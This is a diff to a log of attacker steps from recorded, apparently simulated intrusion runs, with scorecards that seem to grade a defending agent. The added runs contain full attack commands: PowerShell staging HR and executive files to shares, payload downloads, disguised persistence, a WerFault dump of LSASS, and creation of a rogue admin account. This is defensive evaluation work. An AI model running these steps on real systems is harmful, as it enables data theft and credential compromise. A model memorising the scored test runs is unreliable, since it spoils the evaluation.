@@ -1,4 +1,4 @@
-# Attacker steps extracted from 29 recorded runs: record _id, log time, host, step. Long commands are cut off.
+# Attacker steps extracted from 31 recorded runs: record _id, log time, host, step. Long commands are cut off.
 
 ## A1 (1307 log records that day)
    481789 11-12T00:00:00 WKS00 START OUTLOOK.EXE -> C:\Windows\System32\odbcconf.exe | odbcconf.exe /a {REGSVR C:\ProgramData\Microsoft\Windows\WER\Temp\svcexec69.rsp} | CORP\jsmith
@@ -719,3 +719,61 @@
    logged-on accounts on SRV-PRINT after the run: svc_printadmin
    logged-on accounts on WKS09 after the run: bwilson, jdoe3, svc_printadmin
    scorecard: breached, 4 passwords exposed, 1 hosts encrypted, 16 effective and 28 off-target actions
+
+## L17 (354 log records that day; practice run, our agent started 26.2 s after the attack)
+   485000 11-12T00:00:00 SRV-WEB WEB 107.83.147.113 /portal/upload 200 Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/
+   485003 11-12T00:00:00 SRV-WEB START w3wp.exe -> powershell.exe | powershell -NoLogo -NoProfile -Command "Get-ChildItem 'C:\\Users\\HR' -Recurse -Include *.docx,*.xlsx,*.pdf | Copy-Item -Destination '\\it-stage04\sync$'" | CORP\svc_web pid 11851
+   485007 11-12T01:24:48 zeek-sensor HTTP SRV-WEB storage.googleapis.com/update/stage2.bin Mozilla/4.0 (compatible; MSIE 7.0)
+   485009 11-12T01:24:48 SRV-WEB RUNKEY entVersion\Run\\Desktop\Helpdesk-Rolling-Scheduler = C:\ProgramData\Adobe\ARM\AdobeGCInvoker-Utility.exe CORP\svc_web
+   485010 11-12T01:24:48 SRV-WEB TASK \Desktop\Helpdesk-Rolling-Scheduler C:\Program Files (x86)\Mozilla Maintenance Service\maintenanceservice.exe CORP\svc_web
+   485012 11-12T01:24:53 SRV-WEB NET svchost.exe 142.250.80.4 NT AUTHORITY\SYSTEM
+   485014 11-12T01:29:28 SRV-WEB NET svchost.exe 20.190.159.0 NT AUTHORITY\SYSTEM
+   485016 11-12T01:37:04 SRV-WEB NET svchost.exe 140.82.112.3 NT AUTHORITY\SYSTEM
+   485018 11-12T01:44:19 SRV-WEB NET svchost.exe 142.250.80.4 NT AUTHORITY\SYSTEM
+   485020 11-12T01:58:59 SRV-WEB NET svchost.exe 20.190.159.0 NT AUTHORITY\SYSTEM
+   485022 11-12T02:04:37 SRV-WEB NET svchost.exe 140.82.112.3 NT AUTHORITY\SYSTEM
+   485023 11-12T03:04:03 SRV-WEB START services.exe -> powershell.exe | powershell -NoProfile -Command "foreach ($c in $targets) { Get-LocalGroupMember -Group 'Administrators' -ComputerName $c }" | CORP\svc_web pid 12105
+   485086 11-12T03:04:03 SRV-WEB START powershell.exe -> WerFault.exe | WerFault.exe -u -p 672 -s 1 | NT AUTHORITY\SYSTEM pid 12189
+   485087 11-12T03:04:03 SRV-WEB LSASS WerFault.exe
+   485116 11-12T02:45:31 WKS08 TASK \User\BackupDocs C:\Windows\System32\robocopy.exe C:\Users\rlopez\Documents \\fileserver\backup$ CORP\rlopez
+   485155 11-12T00:00:50 SRV-WEB NET svchost.exe 3.89.59.12 NT AUTHORITY\SYSTEM
+   485158 11-12T00:00:54 WKS02 TASK \User\WeeklyReport C:\Windows\System32\robocopy.exe C:\Users\ngarcia2\Documents \\fileserver\backup$ CORP\ngarcia2
+   485181 11-12T05:01:53 DC01 START WmiPrvSE.exe -> AdobeGCInvoker-Utility.exe | AdobeGCInvoker-Utility.exe -svc | CORP\Administrator pid 13199
+   485183 11-12T05:01:53 DC01 RUNKEY entVersion\Run\\Desktop\Helpdesk-Rolling-Scheduler = C:\ProgramData\Adobe\ARM\AdobeGCInvoker-Utility.exe CORP\Administrator
+   485185 11-12T05:01:53 DC01 NET svchost.exe 104.16.85.20 NT AUTHORITY\SYSTEM
+   485187 11-12T05:01:53 DC01 NET svchost.exe 104.16.85.20 NT AUTHORITY\SYSTEM
+   485189 11-12T05:01:53 DC01 NET svchost.exe 104.16.85.20 NT AUTHORITY\SYSTEM
+   485191 11-12T05:01:53 DC01 NET svchost.exe 104.16.85.20 NT AUTHORITY\SYSTEM
+   485193 11-12T05:01:53 DC01 NET svchost.exe 104.16.85.20 NT AUTHORITY\SYSTEM
+   485195 11-12T05:01:53 DC01 NET svchost.exe 104.16.85.20 NT AUTHORITY\SYSTEM
+   485199 11-12T06:25:50 zeek-sensor HTTP DC01 storage.googleapis.com/update/stage2.bin Mozilla/4.0 (compatible; MSIE 7.0)
+   485201 11-12T06:25:50 DC01 RUNKEY entVersion\Run\\Desktop\Helpdesk-Rolling-Scheduler = C:\ProgramData\Microsoft\EdgeUpdate\MicrosoftEdgeUpdate.exe CORP\Administrator
+   485202 11-12T06:25:50 DC01 TASK \Desktop\Helpdesk-Rolling-Scheduler C:\Program Files (x86)\Mozilla Maintenance Service\maintenanceservice.exe CORP\Administrator
+   485204 11-12T06:25:55 DC01 NET svchost.exe 142.250.80.4 NT AUTHORITY\SYSTEM
+   485206 11-12T06:35:36 DC01 NET svchost.exe 20.190.159.0 NT AUTHORITY\SYSTEM
+   485208 11-12T06:43:21 DC01 NET svchost.exe 140.82.112.3 NT AUTHORITY\SYSTEM
+   485210 11-12T06:48:00 DC01 NET svchost.exe 142.250.80.4 NT AUTHORITY\SYSTEM
+   485212 11-12T07:01:55 DC01 NET svchost.exe 20.190.159.0 NT AUTHORITY\SYSTEM
+   485216 11-12T07:11:47 DC01 NET svchost.exe 140.82.112.3 NT AUTHORITY\SYSTEM
+   485241 11-12T07:36:32 SRV-WEB NET svchost.exe 20.73.194.11 NT AUTHORITY\SYSTEM
+   485280 11-12T09:06:37 SRV-WEB NET svchost.exe 20.190.159.0 NT AUTHORITY\SYSTEM
+   485328 11-12T09:07:35 WKS10 TASK \IT\HealthCheck C:\Windows\System32\robocopy.exe C:\Users\jdoe2\Documents \\fileserver\backup$ CORP\jdoe2
+   sweep 31
+   485213 11-12T07:07:11 DC01 4720 creates CORP\svc_update
+   485214 11-12T07:07:11 DC01 4732 svc_update into Administrators
+   logged-on accounts on DC01 after the run: Administrator, svc_backup
+   logged-on accounts on SRV-WEB after the run: svc_appadmin, Administrator, svc_mgmtadmin
+   scorecard: 83.4, evicted, 3 passwords exposed, 0 hosts encrypted, 10 effective and 0 off-target actions
+
+## O3 (273 log records that day; started by us as a practice run, but defended by another, unidentified agent)
+   484917 11-12T00:00:00 WKS20 START OUTLOOK.EXE -> powershell.exe | powershell -NoLogo -NoProfile -Command "Compress-Archive -Path 'C:\\Users\\Exec\\*' -DestinationPath '\\svc-stage03\sync$\\exec.zip'" | CORP\jsmith pid 25753
+   484919 11-12T00:00:00 WKS20 NET svchost.exe 45.9.46.42 NT AUTHORITY\SYSTEM
+   484920 11-12T00:00:00 WKS20 RUNKEY entVersion\Run\\Microsoft\SecOpsPeriodicCompliance = C:\ProgramData\Microsoft\EdgeUpdate\MicrosoftEdgeUpdater.exe CORP\jsmith
+   484923 11-12T01:35:06 zeek-sensor HTTP WKS20 cdn.jsdelivr.net/update/stage2.bin Mozilla/4.0 (compatible; MSIE 7.0)
+   484965 11-12T01:40:42 WKS19 TASK \User\WeeklyReport C:\Windows\System32\robocopy.exe C:\Users\tchen2\Documents \\fileserver\backup$ CORP\tchen2
+   485051 11-12T02:58:34 WKS20 NET svchost.exe 104.16.85.20 NT AUTHORITY\SYSTEM
+   485054 11-12T03:29:05 WKS04 TASK \User\BackupDocs C:\Windows\System32\robocopy.exe C:\Users\asmith3\Documents \\fileserver\backup$ CORP\asmith3
+   485106 11-12T04:10:02 WKS02 TASK \User\BackupDocs C:\Windows\System32\robocopy.exe C:\Users\kpatel3\Documents \\fileserver\backup$ CORP\kpatel3
+   sweep 0
+   logged-on accounts on WKS20 after the run: bwilson3, tchen2
+   scorecard: 96.6, evicted, 0 passwords exposed, 0 hosts encrypted, 3 effective and 0 off-target actions
